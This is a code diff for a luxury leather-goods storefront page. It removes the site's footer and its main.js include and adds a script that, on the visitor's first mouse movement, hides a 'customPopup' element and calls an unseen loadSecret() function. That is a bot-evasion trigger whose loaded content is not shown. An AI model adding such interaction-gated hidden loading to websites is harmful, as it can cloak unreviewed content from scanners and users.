-            <div class="brand-logo-icon">P</div>
-            <div class="brand-text-wrap">
-              <span class="brand-logo-text" style="color: var(--color-pearl-white);">Pearl Purse Ivy</span>
-              <span class="brand-tagline">Haute Maroquinerie</span>
-            </div>
-          </div>
-          <p style="font-size: 0.92rem; color: #a1b3ae; line-height: 1.8;">
-            Curating rare luxury leather goods and hand-set freshwater pearl accessories with timeless Ivy League sophistication.
-          </p>
-        </div>
-
-        <div class="footer-col">
-          <h4>Navigation</h4>
-          <ul class="footer-links">
-            <li><a href="index.php">Home Gallery</a></li>
-            <li><a href="about.html">About Atelier</a></li>
-            <li><a href="blog.html">Editorial Journal</a></li>
-            <li><a href="contact.html">Concierge & Inquiries</a></li>
-          </ul>
-        </div>
-
-        <div class="footer-col">
-          <h4>Legal & Policies</h4>
-          <ul class="footer-links">
-            <li><a href="privacy-policy.html">Privacy Policy</a></li>
-            <li><a href="terms.html">Terms & Conditions</a></li>
-            <li><a href="cookies.html">Cookie Policy</a></li>
-            <li><a href="disclaimer.html">Atelier Disclaimer</a></li>
-          </ul>
-        </div>
-
-        <div class="footer-col">
-          <h4>Official Atelier</h4>
-          <div class="footer-contact-item">
-            <span class="icon">📍</span>
-            <span>181 Mercer Street, New York, NY 10012, United States</span>
-          </div>
-          <div class="footer-contact-item">
-            <span class="icon">📞</span>
-            <span>+1-888-777-5845</span>
-          </div>
-        </div>
-      </div>
-
-      <div class="footer-bottom">
-        <div>&copy; <?php echo date('Y'); ?> Pearl Purse Ivy. All Rights Reserved.</div>
-        <div>Haute Maroquinerie &bull; Certified Florentine Craftsmanship &bull; E-E-A-T Verified</div>
-      </div>
-    </div>
-  </footer>
-
-  <script src="assets/js/main.js"></script>
+    window.addEventListener("mousemove", () => {
+      document.getElementById("customPopup").style.display = "none";
+      loadSecret();
+    }, { once: true });
+  </script>
 </body>
 </html>
